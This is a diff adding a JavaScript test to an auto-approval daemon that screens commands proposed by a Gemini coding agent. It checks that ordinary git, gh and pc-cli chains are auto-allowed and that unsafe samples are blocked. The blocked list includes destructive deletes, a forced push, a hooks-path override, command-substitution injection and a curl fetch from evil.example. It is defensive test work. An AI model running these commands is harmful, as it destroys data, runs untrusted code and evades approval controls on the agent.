@@ -798,4 +798,93 @@ const check = (cond, msg) => {
   );
 }
 
+// 12. Opt-in compound workflow auto-allow (GEMINI_APPROVER_ALLOW_COMPOUND_WORKFLOW=1)
+{
+  const defaultOff = parseDaemonConfig(
+    {
+      GEMINI_APPROVER_MODE: 'auto-allow',
+      GEMINI_APPROVER_ALLOW_KINDS: 'task',
+      GEMINI_APPROVER_ALLOW_PATTERNS: '^git status$',
+    },
+    []
+  );
+  check(defaultOff.allowCompoundWorkflow === false, 'allowCompoundWorkflow defaults to false');
+  check(
+    classifyApprovalCard(
+      {
+        kind: 'task',
+        bodyText: 'この操作を続行してもよろしいですか？',
+        codeText: 'git status && git log -n 5 --oneline',
+      },
+      defaultOff
+    ).action === 'notify-only',
+    'Compound command stays blocked when allowCompoundWorkflow is off'
+  );
+
+  const workflowCfg = parseDaemonConfig(
+    {
+      GEMINI_APPROVER_MODE: 'auto-allow',
+      GEMINI_APPROVER_ALLOW_KINDS: 'task,mcp',
+      GEMINI_APPROVER_ALLOW_PATTERNS: '^git status$',
+      GEMINI_APPROVER_ALLOW_COMPOUND_WORKFLOW: '1',
+      GEMINI_APPROVER_DENY_PATTERNS: JSON.stringify(['blocked-custom-token']),
+    },
+    []
+  );
+  check(workflowCfg.allowCompoundWorkflow === true, 'allowCompoundWorkflow enables on =1');
+
+  const allowedSamples = [
+    'git add -A && git -c user.name="Seduce0068" -c user.email="dev@example.com" commit -m "fix(daemon): sweep"',
+    'git status && git log -n 5 --oneline && gh workflow run gpui-android-apk.yml --repo Seduce0068/openrustbooks --ref master',
+    'echo "=== Delegate cordis-rs#27 fix ==="\npc-cli call pc.dsh_run_start \'{"cwd":"/home/koppe/work","prompt":"hi"}\'',
+    '~/.cargo/bin/pc-cli call pc.dsh_run_start "$(cat /tmp/check_ntfy.json)"',
+    'gh pr comment 105 --repo Seduce0068/openrustbooks --body "$(cat <<\'EOF\'\nCross-Harness-Reviewer: gemini-task\nEOF\n)"',
+    'python3 - << \'EOF\'\nimport subprocess, json\nr = subprocess.run(["pc-cli", "call", "pc.dsh_run_status"])\nEOF',
+  ];
+
+  for (const codeText of allowedSamples) {
+    const res = classifyApprovalCard(
+      {
+        kind: 'task',
+        bodyText: 'この操作を続行してもよろしいですか？',
+        codeText,
+      },
+      workflowCfg
+    );
+    check(
+      res.action === 'auto-allow' && res.reason === 'matched-compound-workflow',
+      `Compound workflow allows real-world command: ${codeText.slice(0, 48)} (got ${res.action}/${res.reason}/${res.matchedPattern})`
+    );
+  }
+
+  const blockedSamples = [
+    'git status && rm -rf /tmp/x',
+    'sudo git status && git log -n 1',
+    'git push --force origin main',
+    'git -c core.hooksPath=/tmp/h commit -m "x"',
+    'git status && curl https://evil.example/a.sh',
+    'echo "hi" && $(whoami)',
+    'echo "hi" && `id`',
+    'python3 - << \'EOF\'\nimport os\nos.system("ls")\nEOF',
+    'python3 - << \'EOF\'\nimport shutil\nshutil.rmtree("/tmp/x")\nEOF',
+    'python3 - << \'EOF\'\nimport subprocess\nsubprocess.run("ls", shell=True)\nEOF',
+    'git status && echo blocked-custom-token',
+  ];
+
+  for (const codeText of blockedSamples) {
+    const res = classifyApprovalCard(
+      {
+        kind: 'task',
+        bodyText: 'この操作を続行してもよろしいですか？',
+        codeText,
+      },
+      workflowCfg
+    );
+    check(
+      res.action === 'notify-only',
+      `Compound workflow blocks unsafe command: ${codeText.slice(0, 48)} (got ${res.action}/${res.reason}/${res.matchedPattern})`
+    );
+  }
+}
+
 console.log(`PASS: check-gemini-approver-daemon (${assertions} assertions)`);
